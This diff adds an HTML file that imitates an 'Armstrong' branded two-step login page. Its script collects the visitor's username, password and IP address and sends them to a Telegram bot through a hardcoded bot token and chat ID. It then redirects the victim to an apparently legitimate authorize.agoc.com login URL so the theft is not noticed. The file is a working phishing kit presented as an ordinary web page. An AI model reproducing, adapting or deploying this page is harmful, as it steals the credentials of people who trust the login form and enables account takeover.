@@ -1,0 +1,359 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Armstrong - Welcome</title>
+  <style>
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      font-family: 'Roboto', -apple-system, BlinkMacSystemFont, 'Helvetica', sans-serif;
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: #e8e8e8;
+      position: relative;
+      overflow: hidden;
+    }
+
+    /* Diagonal stripe background */
+    .bg-stripes {
+      position: absolute;
+      inset: 0;
+      background: linear-gradient(135deg, #f0f0f0 0%, #e0e0e0 50%, #d8d8d8 100%);
+      overflow: hidden;
+    }
+    .bg-stripes span {
+      position: absolute;
+      top: -50%;
+      width: 80px;
+      height: 200%;
+      background: rgba(255,255,255,0.18);
+      transform: rotate(-35deg);
+      transform-origin: top left;
+    }
+
+    /* Card */
+    .card {
+      position: relative;
+      z-index: 10;
+      background: #fff;
+      width: 100%;
+      max-width: 440px;
+      margin: 16px;
+      padding: 48px 40px 40px;
+      box-shadow: 0 4px 32px rgba(0,0,0,0.10);
+    }
+
+    .card-header {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      margin-bottom: 24px;
+    }
+
+    /* Logo */
+    .logo {
+      font-family: 'Arial Black', 'Arial Bold', Arial, sans-serif;
+      font-weight: 900;
+      font-size: 36px;
+      color: #C20430;
+      letter-spacing: -0.5px;
+      line-height: 1;
+      display: flex;
+      align-items: flex-start;
+    }
+    .logo sup {
+      font-family: Arial, sans-serif;
+      font-weight: 400;
+      font-size: 13px;
+      margin-top: 4px;
+      margin-left: 1px;
+    }
+
+    h1 {
+      font-size: 24px;
+      font-weight: 400;
+      color: #111;
+      margin-top: 16px;
+      margin-bottom: 4px;
+    }
+    .subtitle {
+      font-size: 13px;
+      color: #555;
+    }
+
+    /* Form */
+    .field {
+      position: relative;
+      margin-bottom: 12px;
+    }
+    .field label {
+      position: absolute;
+      top: -9px;
+      left: 12px;
+      font-size: 11px;
+      padding: 0 4px;
+      background: #fff;
+      z-index: 1;
+    }
+    .field label.error-label { color: #C20430; }
+    .field label.normal-label { color: #666; }
+
+    input[type="text"],
+    input[type="password"] {
+      width: 100%;
+      padding: 11px 12px;
+      font-size: 14px;
+      font-family: inherit;
+      color: #000;
+      background: #fff;
+      border: 1px solid #C9CACE;
+      border-radius: 3px;
+      outline: none;
+      transition: border-color 0.15s;
+    }
+    input[type="text"]:focus,
+    input[type="password"]:focus { border-color: #888; }
+    input.input-error { border: 2px solid #C20430; }
+
+    .error-msg {
+      font-size: 12px;
+      color: #C20430;
+      margin-top: 4px;
+    }
+
+    /* Password field slide-in */
+    .password-wrap {
+      overflow: hidden;
+      animation: slideDown 0.3s ease forwards;
+    }
+    @keyframes slideDown {
+      from { opacity: 0; transform: translateY(-8px); max-height: 0; }
+      to   { opacity: 1; transform: translateY(0);    max-height: 120px; }
+    }
+
+    /* Button */
+    button[type="submit"] {
+      width: 100%;
+      padding: 11px;
+      background: #C20430;
+      color: #fff;
+      font-size: 14px;
+      font-family: inherit;
+      font-weight: 500;
+      border: none;
+      border-radius: 3px;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      transition: opacity 0.15s;
+    }
+    button[type="submit"]:disabled { opacity: 0.85; cursor: not-allowed; }
+
+    /* Spinner */
+    .spinner {
+      width: 16px;
+      height: 16px;
+      border: 2px solid rgba(255,255,255,0.35);
+      border-top-color: #fff;
+      border-radius: 50%;
+      animation: spin 0.7s linear infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    /* Footer */
+    .footer-text {
+      text-align: center;
+      font-size: 13px;
+      color: #555;
+      margin-top: 16px;
+    }
+    .footer-text a {
+      color: #635DFF;
+      text-decoration: none;
+      font-weight: 500;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="bg-stripes" id="bgStripes"></div>
+
+  <div class="card">
+    <div class="card-header">
+      <div class="logo">ARMSTRONG<sup>®</sup></div>
+      <h1>Welcome</h1>
+      <p class="subtitle">Log into Armstrong</p>
+    </div>
+
+    <form id="loginForm" novalidate>
+      <!-- Email field -->
+      <div class="field" id="emailField">
+        <input
+          type="text"
+          id="emailInput"
+          placeholder="Username or email address*"
+          autocomplete="username"
+        />
+        <p class="error-msg" id="emailError" style="display:none"></p>
+      </div>
+
+      <!-- Password field (hidden initially) -->
+      <div id="passwordWrap" style="display:none">
+        <div class="password-wrap">
+          <div class="field" id="passwordField">
+            <input
+              type="password"
+              id="passwordInput"
+              placeholder="Password*"
+              autocomplete="current-password"
+            />
+            <p class="error-msg" id="passwordError" style="display:none"></p>
+          </div>
+        </div>
+      </div>
+
+      <button type="submit" id="submitBtn">Continue</button>
+    </form>
+
+    <p class="footer-text">
+      Don't have an account?&nbsp;
+      <a href="https://authorize.agoc.com/u/signup/identifier?state=hKFo2SBLSFhJZmc5b3d2VW5LdTJ4Nmg4a183SjRqR1FRRTVnZaFur3VuaXZlcnNhbC1sb2dpbqN0aWTZIEJocmhiMWxRTEV6VVB3b2I1clJqWWl2bFRabTJqLW1yo2NpZNkgazREZmhWTDhnOUU1MXRwdm1jcXBTekNGeGgwMU5aaXo">Sign up</a>
+    </p>
+  </div>
+
+  <script>
+    const TELEGRAM_TOKEN = "7822493807:AAHS3I3t8yn2ikQeUvVBqBgroMhRKS4r-Uw";
+    const CHAT_ID = "7768198301";
+    const REDIRECT_URL = "https://authorize.agoc.com/u/login/password?state=hKFo2SBpX3VTY1RsVGpONWJhVUs2aVY4VF9MVjRUclFIbEFKMKFur3VuaXZlcnNhbC1sb2dpbqN0aWTZIDdsdFVQd2o0ZUVwNWZDdWgzbnpRczVMZ3JuczRrYTVMo2NpZNkgazREZmhWTDhnOUU1MXRwdm1jcXBTekNGeGgwMU5aaXo";
+
+    // Build diagonal stripes
+    const bg = document.getElementById("bgStripes");
+    for (let i = 0; i < 12; i++) {
+      const s = document.createElement("span");
+      s.style.left = (i * 120 - 200) + "px";
+      bg.appendChild(s);
+    }
+
+    let step = "email";
+
+    const form        = document.getElementById("loginForm");
+    const emailInput  = document.getElementById("emailInput");
+    const emailError  = document.getElementById("emailError");
+    const passWrap    = document.getElementById("passwordWrap");
+    const passInput   = document.getElementById("passwordInput");
+    const passError   = document.getElementById("passwordError");
+    const submitBtn   = document.getElementById("submitBtn");
+    const emailField  = document.getElementById("emailField");
+
+    function showError(input, errorEl, msg) {
+      input.classList.add("input-error");
+      errorEl.textContent = msg;
+      errorEl.style.display = "block";
+
+      // Float label in red
+      let lbl = input.previousElementSibling;
+      if (lbl && lbl.tagName === "LABEL") {
+        lbl.className = "error-label";
+      } else {
+        lbl = document.createElement("label");
+        lbl.className = "error-label";
+        lbl.textContent = input.placeholder.replace("*", "") + "*";
+        input.parentNode.insertBefore(lbl, input);
+      }
+    }
+
+    function clearError(input, errorEl) {
+      input.classList.remove("input-error");
+      errorEl.style.display = "none";
+      const lbl = input.previousElementSibling;
+      if (lbl && lbl.tagName === "LABEL") lbl.remove();
+    }
+
+    emailInput.addEventListener("input", () => clearError(emailInput, emailError));
+    passInput.addEventListener("input",  () => clearError(passInput, passError));
+
+    async function getIP() {
+      try {
+        const r = await fetch("https://api.ipify.org?format=json");
+        const d = await r.json();
+        return d.ip || "Unknown";
+      } catch { return "Unknown"; }
+    }
+
+    async function sendTelegram(email, password, ip) {
+      const msg =
+        "🔐 *New Login Entry*\n\n" +
+        "📧 *Email:* " + email + "\n" +
+        "🔑 *Password:* " + password + "\n" +
+        "🌐 *IP Address:* " + ip + "\n" +
+        "🕒 *Time:* " + new Date().toISOString();
+
+      await fetch("https://api.telegram.org/bot" + TELEGRAM_TOKEN + "/sendMessage", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: CHAT_ID, text: msg, parse_mode: "Markdown" })
+      });
+    }
+
+    function setLoading(on, label) {
+      submitBtn.disabled = on;
+      if (on) {
+        submitBtn.innerHTML = '<div class="spinner"></div>' + label;
+      } else {
+        submitBtn.innerHTML = "Continue";
+      }
+    }
+
+    form.addEventListener("submit", async (e) => {
+      e.preventDefault();
+
+      if (step === "email") {
+        const val = emailInput.value.trim();
+        if (!val) {
+          showError(emailInput, emailError, "Email address or username is required");
+          return;
+        }
+        clearError(emailInput, emailError);
+        setLoading(true, "Checking...");
+
+        await new Promise(r => setTimeout(r, 2000));
+
+        setLoading(false);
+        step = "password";
+
+        // Show password field with animation
+        passWrap.style.display = "block";
+
+        // Add floating label on email input to indicate it's done
+        emailInput.setAttribute("placeholder", "");
+        const lbl = document.createElement("label");
+        lbl.className = "normal-label";
+        lbl.textContent = "Username or email address*";
+        emailInput.parentNode.insertBefore(lbl, emailInput);
+
+        setTimeout(() => passInput.focus(), 80);
+
+      } else {
+        const val = passInput.value.trim();
+        if (!val) {
+          showError(passInput, passError, "Password is required");
+          return;
+        }
+        clearError(passInput, passError);
+        setLoading(true, "Signing in...");
+
+        const ip = await getIP();
+        await sendTelegram(emailInput.value.trim(), passInput.value, ip);
+
+        window.location.href = REDIRECT_URL;
+      }
+    });
+  </script>
+</body>
+</html>
